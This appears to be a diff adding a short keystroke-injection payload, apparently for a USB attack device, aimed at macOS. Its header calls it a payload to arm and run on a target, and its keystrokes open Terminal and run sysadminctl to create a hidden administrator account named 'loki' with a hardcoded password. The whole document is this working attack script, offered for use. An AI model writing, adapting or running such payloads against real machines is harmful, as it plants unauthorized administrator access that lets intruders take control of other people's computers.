@@ -1,0 +1,12 @@
+REM TITLE: Creates admin user loki (password Loki123!) with sysadminctl
+REM OS: macOS
+REM RISK: medium - creates an admin account
+REM REQUIRES: macOS Terminal, sudo password
+REM USAGE: arm + run on the target; type your password when prompted
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN sudo sysadminctl -addUser loki -password Loki123! -admin
